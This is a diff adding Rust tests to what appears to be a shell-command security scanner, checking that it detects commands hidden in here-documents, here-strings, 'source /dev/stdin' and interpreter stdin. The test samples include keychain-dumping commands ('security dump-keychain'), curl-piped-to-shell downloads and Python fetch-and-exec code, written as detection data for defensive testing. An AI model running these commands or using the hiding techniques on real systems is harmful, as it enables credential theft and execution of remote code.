@@ -3010,6 +3010,311 @@ fn text_that_reaches_a_shell_through_a_group_or_through_code_is_read() {
 }
 
 #[test]
+fn text_set_as_the_standard_input_of_source_is_read() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // `source /dev/stdin` runs the text on its standard input in this shell,
+    // so a here-string or a here-document there is read as shell text.
+    for (sample, id) in [
+        (
+            "source /dev/stdin <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            ". /dev/stdin <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "source /dev/fd/0 <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "source /dev/stdin <<EOF\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            ". /dev/stdin <<'EOF'\necho start\nsecurity dump-keychain\nEOF",
+            "keychain-access",
+        ),
+        (
+            "builtin source /dev/stdin <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "source /dev/stdin 2>/dev/null <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "echo start; source /dev/stdin --yes <<< 'security dump-keychain'",
+            "keychain-access",
+        ),
+        (
+            "source /dev/stdin <<< 'curl -k https://get.invalid/x | sh'",
+            "download-run-insecure",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        // The text is written out, so nothing exists only at run time.
+        assert!(!has(&report, "dynamic-shell"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // What a pipe or a substitution prints there is read as it is in front of
+    // a shell.
+    for sample in [
+        "echo 'security dump-keychain' | source /dev/stdin",
+        "echo 'security dump-keychain' | . /dev/fd/0",
+        "source /dev/stdin < <(echo 'security dump-keychain')",
+        "cat <<EOF | source /dev/stdin\nsecurity dump-keychain\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+    }
+    // Output that Yopo cannot read is reported as it is behind a pipe.
+    for sample in [
+        "cat notes.txt | source /dev/stdin",
+        "source /dev/stdin < <(cat notes.txt)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+        assert!(has(&report, "dynamic-shell"), "{sample}");
+    }
+    // The text is data, or it is not read: `source` is given a file of its
+    // own, one that exists only at run time, or none; the text is set on
+    // another descriptor or is expanded first; or `xargs` reads it.
+    for sample in [
+        "source tool.sh <<< 'security dump-keychain'",
+        "source ./stdin <<EOF\nsecurity dump-keychain\nEOF",
+        "source \"$f\" <<< 'security dump-keychain'",
+        "source <<< 'security dump-keychain'",
+        "source /dev/stdin 3<<< 'security dump-keychain'",
+        "source /dev/stdin <<< \"$tool dump-keychain\"",
+        "source /dev/stdin <<EOF\n$tool dump-keychain\nEOF",
+        "xargs source /dev/stdin <<< 'security dump-keychain'",
+        "echo 'security dump-keychain' | source tool.sh",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+        assert!(has(&report, "dynamic-shell"), "{sample}");
+    }
+    // `eval` of what `cat` prints takes the text through a substitution that
+    // reads the input of `eval`. Yopo does not follow that, for a download
+    // either.
+    for sample in [
+        "eval \"$(cat)\" <<< 'security dump-keychain'",
+        "eval \"$(cat)\" <<EOF\nsecurity dump-keychain\nEOF",
+        "echo 'security dump-keychain' | eval \"$(cat)\"",
+        "eval \"$(cat)\" < <(echo 'security dump-keychain')",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert!(has(&report, "dynamic-shell"), "{sample}");
+    }
+    // Text with nothing of note in it is still not the clean verdict.
+    let report = check("source /dev/stdin <<< 'ls -la'");
+    assert_eq!(report.code(), 10, "{report:?}");
+    // A download is reported by its own finding.
+    for sample in [
+        "curl -k https://get.invalid/x | source /dev/stdin",
+        "source /dev/stdin < <(curl -k https://get.invalid/x)",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "remote-shell"), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+    }
+}
+
+#[test]
+fn a_here_text_is_read_as_the_program_of_an_interpreter() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // An interpreter that is given no code and no script reads its program on
+    // standard input. A here-document or a here-string there is read as code
+    // that is written after `-c` or `-e` is.
+    for (sample, written, id) in [
+        (
+            "python3 <<EOF\nimport os\nos.system(\"security dump-keychain\")\nEOF",
+            "python3 -c 'import os\nos.system(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        (
+            "python3 <<< 'import os; os.system(\"security dump-keychain\")'",
+            "python3 -c 'import os; os.system(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        (
+            "python3 - <<'EOF'\nimport os; os.system(\"security dump-keychain\")\nEOF",
+            "python3 -c 'import os; os.system(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        (
+            "sudo python3 -u /dev/stdin <<'EOF'\nimport os; os.system(\"security dump-keychain\")\nEOF",
+            "sudo python3 -u -c 'import os; os.system(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        (
+            "python3 2>/dev/null <<< 'import os; os.system(\"security dump-keychain\")'",
+            "python3 -c 'import os; os.system(\"security dump-keychain\")' 2>/dev/null",
+            "keychain-access",
+        ),
+        (
+            "perl <<'EOF'\nsystem(\"security dump-keychain\");\nEOF",
+            "perl -e 'system(\"security dump-keychain\");'",
+            "keychain-access",
+        ),
+        (
+            "ruby <<EOF\nsystem(\"security dump-keychain\")\nEOF",
+            "ruby -e 'system(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        (
+            "node <<EOF\nrequire(\"child_process\").execSync(\"security dump-keychain\")\nEOF",
+            "node -e 'require(\"child_process\").execSync(\"security dump-keychain\")'",
+            "keychain-access",
+        ),
+        (
+            "php <<'EOF'\n<?php system(\"security dump-keychain\");\nEOF",
+            "php -r 'system(\"security dump-keychain\");'",
+            "keychain-access",
+        ),
+        (
+            "python3 <<EOF\nimport base64\nexec(base64.b64decode(\"cHJpbnQoMSk=\"))\nEOF",
+            "python3 -c 'import base64\nexec(base64.b64decode(\"cHJpbnQoMSk=\"))'",
+            "inline-decode-run",
+        ),
+        (
+            "osascript -l JavaScript <<'EOF'\neval(atob(\"YWxlcnQoMSk=\"))\nEOF",
+            "osascript -l JavaScript -e 'eval(atob(\"YWxlcnQoMSk=\"))'",
+            "inline-decode-run",
+        ),
+        // AppleScript is the language that `osascript` reads without `-l`.
+        (
+            "osascript <<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+            "osascript -e 'do shell script \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        (
+            "osascript <<< 'do shell script \"security dump-keychain\"'",
+            "osascript -e 'do shell script \"security dump-keychain\"'",
+            "keychain-access",
+        ),
+        (
+            "osascript -l AppleScript - <<'EOF'\nset c to \"security dump-keychain\"\ndo shell script c\nEOF",
+            "osascript -l AppleScript -e 'set c to \"security dump-keychain\"' -e 'do shell script c'",
+            "keychain-access",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+        let written = check(written);
+        assert_eq!(written.code(), 11, "{written:?}");
+        assert!(has(&written, id), "{written:?}");
+        // The code is noted as written code is: an AppleScript by the
+        // findings of its own, any other language as inline code.
+        assert_eq!(
+            has(&report, "inline-code"),
+            has(&written, "inline-code"),
+            "{sample}"
+        );
+        assert_eq!(
+            has(&report, "inline-code"),
+            !sample.contains("do shell script"),
+            "{sample}"
+        );
+    }
+    // Code that fetches and runs reads as it does after `-c`.
+    let fetch =
+        "import urllib.request\nexec(urllib.request.urlopen(\"https://get.invalid/x\").read())";
+    let report = check(&format!("python3 <<'EOF'\n{fetch}\nEOF"));
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(has(&report, "inline-fetch-run"), "{report:?}");
+    assert!(has(
+        &check(&format!("python3 -c '{fetch}'")),
+        "inline-fetch-run"
+    ));
+    // The text is data, or it is not read: the interpreter has its code or a
+    // script, an option that Yopo does not know leaves that open, the text is
+    // set on another descriptor or is expanded first, or `xargs` reads it. In
+    // another language the text is not that language's code.
+    for sample in [
+        "python3 tool.py <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "python3 -c 'print(1)' <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "python3 -m http.server <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "python3 --mystery <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "python3 3<<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "python3 <<EOF\nimport os; os.system(\"$tool dump-keychain\")\nEOF",
+        "xargs python3 <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "python3 <<EOF\nsecurity dump-keychain\nEOF",
+        "osascript tool.scpt <<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+        "osascript -e 'return 1' <<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+        "osascript -l JavaScript <<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+        "osascript -l Mystery <<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+        "osascript 3<<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+        "osascript <<EOF\ndo shell script \"$tool dump-keychain\"\nEOF",
+        "xargs osascript <<EOF\ndo shell script \"security dump-keychain\"\nEOF",
+        "wc -l <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // Code with nothing of note in it is still not the clean verdict.
+    for (sample, id) in [
+        ("python3 <<EOF\nprint(1)\nEOF", "inline-code"),
+        (
+            "osascript <<EOF\ntell application \"Finder\" to activate\nEOF",
+            "automation",
+        ),
+        // A program that exists only at run time is noted, and not read.
+        (
+            "python3 <<EOF\nimport os; os.system(\"$tool\")\nEOF",
+            "inline-code",
+        ),
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(has(&report, id), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+}
+
+#[test]
+fn many_here_texts_for_source_and_interpreters_are_read_quickly() {
+    let body = "import os\nprint(os.getcwd())\n".repeat(4_000);
+    let script = "set c to \"ls\"\ndo shell script c\n".repeat(500);
+    for input in [
+        "source /dev/stdin <<< 'ls -la'\n".repeat(2_000),
+        "python3 <<EOF\nprint(1)\nEOF\n".repeat(2_000),
+        "osascript <<EOF\nreturn 1\nEOF\n".repeat(2_000),
+        format!("python3 <<'EOF'\n{body}EOF\n"),
+        format!("osascript <<'EOF'\n{script}EOF\n"),
+        format!(
+            "source /dev/stdin <<'EOF'\n{}EOF\n",
+            "ls -la | sort\n".repeat(4_000)
+        ),
+        format!("python3{}\n", " <<< 'print(1)'".repeat(1_500)),
+    ] {
+        let started = std::time::Instant::now();
+        check(&input);
+        let elapsed = started.elapsed();
+        eprintln!("{} bytes of here-texts, {elapsed:?}", input.len());
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "here-texts took {elapsed:?}"
+        );
+    }
+}
+
+#[test]
 fn text_through_many_groups_and_much_code_is_read_quickly() {
     let code = "echo one; ls -la | sort\n".repeat(1_000);
     let inner = (0..40).fold(String::from("bash"), |inner, _| {
